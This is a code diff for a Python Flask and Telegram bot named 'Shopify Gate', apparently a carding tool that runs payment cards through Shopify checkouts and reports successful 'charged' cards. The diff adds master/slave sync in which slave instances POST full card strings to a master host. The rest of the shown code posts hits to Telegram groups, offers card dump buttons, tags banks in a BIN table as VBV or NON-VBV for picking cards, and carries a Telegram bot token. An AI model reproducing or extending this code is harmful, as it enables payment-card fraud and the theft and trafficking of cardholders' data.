@@ -1,9 +1,9 @@
 #!/usr/bin/env python3
 """
-Shopify Gate v3.4 — MULTI-GC (2 default) + per-GC ON/OFF toggle (owner only),
-GC add/remove from Telegram, CHARGED-ONLY push with BIN + bank + VBV tag,
-admin dump buttons, premium emojis. Lean flow: discovery -> checkout init ->
-2 proposals -> PCI (4 vaults) -> submit (renegotiation+retries) -> poll verdict.
+Shopify Gate v3.5 — MASTER/SLAVE multi-host sync.
+Master: bot poll + registry + dumps. Slave: bot off, groups master se pull,
+hits master ko report. MULTI-GC (2 default) + per-GC ON/OFF toggle (owner only),
+GC add/remove from Telegram, CHARGED-ONLY push with BIN + bank + VBV tag.
 Admin bot buttons: [Mix dump] [Charged-only dump] [Stats] [Status] [Groups]
 """
 
@@ -31,8 +31,19 @@ PORT = int(os.environ.get("PORT", "8090"))
 # ────────────────────────────────────────────────────────────
 TELEGRAM_BOT_TOKEN = os.environ.get("TELEGRAM_BOT_TOKEN", "9075648807:AAHhJ8WWJdsj1qLeZCaLaaqBrErFwMVARH8")
 TELEGRAM_CHAT_ID   = os.environ.get("TELEGRAM_CHAT_ID", "-1003891414952")   # GC #1
-TELEGRAM_CHAT_ID_2 = os.environ.get("TELEGRAM_CHAT_ID_2", "-1003777334189") # GC #2 — edit or /addgc /delgc
+TELEGRAM_CHAT_ID_2 = os.environ.get("TELEGRAM_CHAT_ID_2", "-1005870644510") # GC #2 — edit or /addgc /delgc
 ADMIN_CHAT_ID      = os.environ.get("ADMIN_CHAT_ID", "7335579195")
+
+# ────────────────────────────────────────────────────────────
+# MULTI-HOST SYNC
+#   MASTER (MASTER_URL khaali): bot poll ON, registry authoritative
+#   SLAVE  (MASTER_URL set)   : bot poll OFF, groups master se pull, hits master ko POST
+# ────────────────────────────────────────────────────────────
+MASTER_URL   = os.environ.get("MASTER_URL", "").strip().rstrip("/")
+SYNC_SECRET  = os.environ.get("SYNC_SECRET", "onyx-sync-change-me")
+SYNC_INTERVAL = max(3, int(os.environ.get("SYNC_INTERVAL", "8")))
+IS_SLAVE     = bool(MASTER_URL)
+BOT_ENABLED  = os.environ.get("BOT_ENABLED", "1") not in ("0", "false", "False", "no") and not IS_SLAVE
 
 START_TIME = time.time()
 _last_update_id = [0]
@@ -78,6 +89,7 @@ EMOJI = {
     "dino":      '<tg-emoji emoji-id="5303059389534466718">🦖</tg-emoji>',
     "bookmark":  '<tg-emoji emoji-id="5237868881267153432">🔖</tg-emoji>',
     "lock":      '<tg-emoji emoji-id="5373189556878640011">🔒</tg-emoji>',
+    "link":      '<tg-emoji emoji-id="5373156509295237166">🔗</tg-emoji>',
 }
 
 # ────────────────────────────────────────────────────────────
@@ -130,6 +142,18 @@ def _groups_load():
             g.setdefault("title", g["chat_id"])
             g["enabled"] = bool(g.get("enabled", True))
         _groups_save()
+
+
+def _groups_replace(items):
+    clean = []
+    for g in items or []:
+        if not isinstance(g, dict) or not g.get("chat_id"):
+            continue
+        cid = str(g["chat_id"])
+        clean.append({"chat_id": cid, "title": g.get("title") or cid, "enabled": bool(g.get("enabled", True))})
+    with _GROUPS_LOCK:
+        _GROUPS[:] = clean
+    _groups_save()
 
 
 def _groups_all():
@@ -208,6 +232,42 @@ def _group_toggle(chat_id):
 
 
 # ────────────────────────────────────────────────────────────
+# SYNC WORKERS
+# ────────────────────────────────────────────────────────────
+def _sync_pull_once():
+    if not IS_SLAVE:
+        return False
+    try:
+        url = f"{MASTER_URL}/sync/groups?secret={urllib.parse.quote(SYNC_SECRET)}"
+        with urllib.request.urlopen(urllib.request.Request(url), timeout=6) as r:
+            d = json.loads(r.read().decode())
+        if d.get("ok"):
+            _groups_replace(d.get("groups") or [])
+            return True
+    except Exception as e:
+        print(f"[sync] pull fail: {e}", flush=True)
+    return False
+
+
+def _sync_loop():
+    time.sleep(1.5)
+    while True:
+        _sync_pull_once()
+        time.sleep(SYNC_INTERVAL)
+
+
+def _sync_report_hit(kind, card_str):
+    if not IS_SLAVE:
+        return
+    try:
+        data = urllib.parse.urlencode({"secret": SYNC_SECRET, "type": kind, "card": card_str}).encode()
+        req = urllib.request.Request(f"{MASTER_URL}/sync/hit", data=data, method="POST")
+        urllib.request.urlopen(req, timeout=6).read()
+    except Exception as e:
+        print(f"[sync] hit report fail: {e}", flush=True)
+
+
+# ────────────────────────────────────────────────────────────
 # HIT STORE — UNLIMITED
 # ────────────────────────────────────────────────────────────
 _HIT_LOG = []
@@ -217,6 +277,7 @@ _HIT_LOCK = threading.Lock()
 def _store_hit(kind, card_str):
     with _HIT_LOCK:
         _HIT_LOG.append({"type": kind, "card": card_str, "ts": time.time()})
+    _sync_report_hit(kind, card_str)
 
 
 def _generate_dump(kind):
@@ -239,7 +300,6 @@ _BIN_LOCK = threading.Lock()
 # 6 or 8 digit prefixes -> bank / country / vbv tag
 BIN_DB = {
     # ── India (VBV enforced) ────────────────────────────────
-    "424242": {"bank": "CHASE / TEST", "country": "US", "vbv": "NON-VBV"},
     "400000": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
     "401200": {"bank": "HDFC BANK", "country": "IN", "vbv": "VBV"},
     "403590": {"bank": "ICICI BANK", "country": "IN", "vbv": "VBV"},
@@ -266,6 +326,7 @@ BIN_DB = {
     "402400": {"bank": "CHASE BANK", "country": "US", "vbv": "NON-VBV"},
     "414709": {"bank": "CAPITAL ONE", "country": "US", "vbv": "NON-VBV"},
     "414720": {"bank": "CHASE BANK", "country": "US", "vbv": "NON-VBV"},
+    "424242": {"bank": "CHASE / TEST", "country": "US", "vbv": "NON-VBV"},
     "426684": {"bank": "BANK OF AMERICA", "country": "US", "vbv": "NON-VBV"},
     "435880": {"bank": "WELLS FARGO", "country": "US", "vbv": "NON-VBV"},
     "441712": {"bank": "CITIBANK US", "country": "US", "vbv": "NON-VBV"},
@@ -308,7 +369,6 @@ BIN_DB = {
     "401233": {"bank": "DBS BANK", "country": "SG", "vbv": "VBV"},
     "421456": {"bank": "OCBC BANK", "country": "SG", "vbv": "VBV"},
     "436789": {"bank": "NAB", "country": "AU", "vbv": "VBV"},
-    "512345": {"bank": "AL RAJHI BANK", "country": "SA", "vbv": "VBV"},
     "456123": {"bank": "ANZ BANK", "country": "AU", "vbv": "VBV"},
     "498765": {"bank": "WESTPAC", "country": "AU", "vbv": "VBV"},
     "353011": {"bank": "JCB / JAPAN", "country": "JP", "vbv": "VBV"},
@@ -382,7 +442,6 @@ def _bin_online_lookup(bin6):
 
 
 def _bin_lookup(number):
-    """Returns dict: bin, brand, bank, country, vbv ('VBV'|'NON-VBV'|'UNKNOWN')."""
     digits = re.sub(r"\D", "", str(number or ""))
     bin6 = digits[:6]
     bin8 = digits[:8]
@@ -607,7 +666,6 @@ def _tg_push_hit(card, currency, result, variant, proxy_status, shop_url):
 
         _store_hit(kind, card_str)
 
-        # ONLY CHARGED to groups. Admin DM = nothing.
         if kind != "charged":
             return
 
@@ -680,7 +738,8 @@ def _groups_panel():
     text = (
         f"{EMOJI['folder']} <b>GROUP REGISTRY</b> {EMOJI['gem']}\n"
         f"{EMOJI['arrow']} Total: <b>{len(gs)}</b> | "
-        f"ON: <b>{sum(1 for g in gs if g.get('enabled'))}</b>\n\n"
+        f"ON: <b>{sum(1 for g in gs if g.get('enabled'))}</b>\n"
+        f"{EMOJI['arrow']} Role: <b>{'SLAVE' if IS_SLAVE else 'MASTER'}</b>\n\n"
         f"{EMOJI['speech']} Dot pe tap = ON/OFF toggle. 🗑 = remove."
     )
     return text, {"inline_keyboard": rows}
@@ -710,6 +769,7 @@ def _handle_bot_command(cmd, chat_id, from_id, chat_type="private", msg=None):
         msg_out = (
             f"{EMOJI['crown']} <b>Onyx Gate — Admin Panel</b> {EMOJI['gem']}\n"
             f"{EMOJI['arrow']} {EMOJI['ok']} <b>State:</b> ONLINE\n"
+            f"{EMOJI['arrow']} {EMOJI['link']} <b>Role:</b> {'SLAVE' if IS_SLAVE else 'MASTER'}\n"
             f"{EMOJI['arrow']} {EMOJI['hourglass']} <b>Uptime:</b> {hrs}h {mins}m {secs}s\n"
             f"{EMOJI['arrow']} {EMOJI['dino']} <b>Bot:</b> @{api_info}\n"
             f"{EMOJI['arrow']} {EMOJI['speaker']} <b>TG API:</b> {'✅ OK' if api_ok else '❌ FAIL — ' + api_info}\n"
@@ -843,7 +903,6 @@ def _handle_callback(cb):
     message_id = m.get("message_id", 0)
     data = cb.get("data", "")
 
-    # group toggle buttons — owner only
     if data.startswith("gpanel|") or data.startswith("gtog|"):
         if str(from_id) != str(ADMIN_CHAT_ID):
             _tg_answer_callback(cb_id, "⛔ Owner only", alert=True)
@@ -2942,6 +3001,28 @@ def shopii_graphql():
                         "Price": "0.00", "Proxy": "not used", "Response": "ERROR", "Status": "false"}), 200
 
 
+# ────────────────────────────────────────────────────────────
+# SYNC ENDPOINTS
+# ────────────────────────────────────────────────────────────
+@app.route("/sync/groups", methods=["GET"])
+def sync_groups():
+    if request.args.get("secret") != SYNC_SECRET:
+        return jsonify({"ok": False, "error": "bad secret"}), 403
+    return jsonify({"ok": True, "role": "SLAVE" if IS_SLAVE else "MASTER", "groups": _groups_all()})
+
+
+@app.route("/sync/hit", methods=["POST"])
+def sync_hit():
+    if request.values.get("secret") != SYNC_SECRET:
+        return jsonify({"ok": False, "error": "bad secret"}), 403
+    kind = request.values.get("type", "charged")
+    card = request.values.get("card", "").strip()
+    if card:
+        with _HIT_LOCK:
+            _HIT_LOG.append({"type": kind, "card": card, "ts": time.time()})
+    return jsonify({"ok": True, "stored": bool(card)})
+
+
 @app.route("/shopii/health", methods=["GET"])
 def health():
     api_ok, api_info = _tg_getme()
@@ -2949,6 +3030,9 @@ def health():
     return jsonify({
         "status": "ok",
         "service": "shopify-gate",
+        "role": "SLAVE" if IS_SLAVE else "MASTER",
+        "master_url": MASTER_URL or None,
+        "bot_enabled": BOT_ENABLED,
         "bot_api": "ok" if api_ok else "fail",
         "bot_username": api_info,
         "uptime_sec": int(time.time() - START_TIME),
@@ -2967,7 +3051,14 @@ def _handle_all(e):
 
 
 _groups_load()
-threading.Thread(target=_bot_poll_loop, daemon=True).start()
+
+if BOT_ENABLED:
+    threading.Thread(target=_bot_poll_loop, daemon=True).start()
+else:
+    print("[bot] poll disabled on this instance (slave)", flush=True)
+
+if IS_SLAVE:
+    threading.Thread(target=_sync_loop, daemon=True).start()
 
 
 if __name__ == "__main__":
